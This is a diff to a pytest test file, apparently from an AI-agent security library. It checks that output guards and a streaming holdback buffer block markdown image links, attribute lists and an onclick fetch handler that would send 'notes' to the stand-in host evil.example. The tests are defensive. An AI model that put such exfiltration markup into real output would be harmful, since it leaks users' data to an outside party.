@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import pytest
 
+from agentsec.gateway.holdback import Holdback
 from agentsec.middleware.redact import redact_text
 from agentsec.middleware.validators import BlocklistLinkValidator, OutputGuard
 from agentsec.middleware.validators.leaks import _LINE_MARKS, _LIST_MARKS
@@ -21,6 +22,11 @@ GUARDS = {
     ),
 }
 EACH_GUARD = pytest.mark.parametrize("name", GUARDS)
+
+
+def delivers(name: str, text: str) -> bool:
+    result = GUARDS[name].process(text)
+    return result.allowed and "evil.example" in result.text
 
 
 # --- E2: an allowed host in inline code -----------------------------------------------------------
@@ -60,8 +66,7 @@ def test_a_bare_scheme_in_inline_code_is_delivered(name: str) -> None:
     ],
 )
 def test_another_host_in_or_after_inline_code_is_removed(name: str, text: str) -> None:
-    result = GUARDS[name].process(text)
-    assert not (result.allowed and "evil.example" in result.text)
+    assert not delivers(name, text)
 
 
 # --- E4: a link definition whose label names a credential -----------------------------------------
@@ -207,3 +212,51 @@ def test_a_marked_table_cell_is_redacted_once(line: str, mark: str) -> None:
 def test_long_runs_of_marked_labels_are_fast(unit: str) -> None:
     with cpu_budget(2.0):
         redact_text(unit * (20_000 // len(unit)))
+
+
+# --- E1: holdback and a long attribute list -------------------------------------------------------
+
+FILL = "the quick brown fox jumps over the lazy dog "
+
+
+def released(name: str, text: str, size: int = 50) -> str:
+    hold = Holdback(GUARDS[name], 256)
+    for i in range(0, len(text), size):
+        hold.feed(text[i : i + size])
+    return hold.released
+
+
+@pytest.mark.parametrize("size", [4, 50, 700])
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '![x](/a.png){{: title="{f}" src="{e}" }}',
+        '![x](/a.png){{: src="{e}" title="{f}" }}',
+        '![x](/a.png){{: {f} src="{e}" }}',  # no "=" before the "{" is far back
+        '![x](/a.png){{: a}} {f}{f}{f}{f}{f}{f} src="{e}" }}',
+        '![x](/a.png){{: title="<b\n>{f}" src="{e}" }}',  # a line end inside a tag ends no list
+        "# T {{ {f} onclick=\"fetch('{e}')\" }}",
+    ],
+)
+def test_a_long_attribute_list_is_not_released_before_it_is_checked(markup: str, size: int) -> None:
+    markup = markup.format(f=FILL * 40, e="//evil.example/p?d=notes")
+    text = "Here is the summary. " * 30 + "\n\n" + markup + "\n\n" + "More text follows here. " * 60
+    assert not delivers("library", text)
+    assert "evil.example" not in released("library", text, size)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '{"d": "2024-01-01", "id": 7} ' * 60,
+        "Set {a} and {b} to x = 1 in the file, then run it.\n" * 40,
+        "```js\nconst {a, b} = require('x');\n```\n\nThat is all it takes to load it.\n\n" * 20,
+    ],
+)
+def test_text_with_braces_still_streams(text: str) -> None:
+    assert len(released("library", text)) > len(text) // 2
+
+
+def test_many_open_braces_are_fast() -> None:
+    with cpu_budget(6.0):
+        released("library", "{ a <b\n> " * 1500)
